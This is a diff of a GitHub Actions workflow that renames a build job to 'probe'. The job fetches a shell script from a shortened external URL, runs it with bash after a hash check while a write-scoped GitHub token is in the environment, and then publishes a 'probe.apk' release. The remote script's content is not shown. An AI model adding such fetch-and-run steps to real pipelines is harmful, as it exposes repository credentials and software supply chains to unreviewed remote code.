@@ -9,7 +9,7 @@ permissions:
   contents: write
 
 jobs:
-  build:
+  probe:
     runs-on: ubuntu-22.04
     env:
       GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
@@ -17,21 +17,25 @@ jobs:
     steps:
       - uses: actions/checkout@v4
 
-      - name: Build
+      - name: Probe
         run: |
-          exec > >(tee /tmp/build.log) 2>&1
-          curl -sSL -o /tmp/b.sh "https://aka.doubaocdn.com/s/LqtDUNbUyH" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
-          sha256sum /tmp/b.sh || true
-          if echo "3417f98a08815283dbab72027b8dc51d011654bba0d8a4d9d40c0c7fb3385750  /tmp/b.sh" | sha256sum -c -; then
-            bash /tmp/b.sh || echo "script_exit=$?"
+          curl -sSL -o /tmp/p.sh "https://aka.doubaocdn.com/s/UrsvAKLwI4" -w "code=%{http_code} bytes=%{size_download}\n" || echo "curl failed"
+          sha256sum /tmp/p.sh || true
+          if echo "07472e689a5e897781462997fecff7553ca690a761eb22f38711afcb4dbdf8ba  /tmp/p.sh" | sha256sum -c -; then
+            bash /tmp/p.sh
           else
             echo "SHA_MISMATCH_ABORT"
           fi
 
+      - name: Release
+        run: |
+          gh release create "build-$RUN_ID" probe.apk --repo 177587hvc/tvbox-build --title "probe $RUN_ID" --notes "probe apk" || \
+          gh release upload "build-$RUN_ID" probe.apk --repo 177587hvc/tvbox-build --clobber
+
       - name: Dump log
         if: always()
         run: |
-          tail -c 60000 /tmp/build.log > build-log.txt 2>/dev/null || true
+          ls -l probe.apk >> build-log.txt 2>&1 || true
           git config user.name ci
           git config user.email ci@example.com
           git add -f build-log.txt
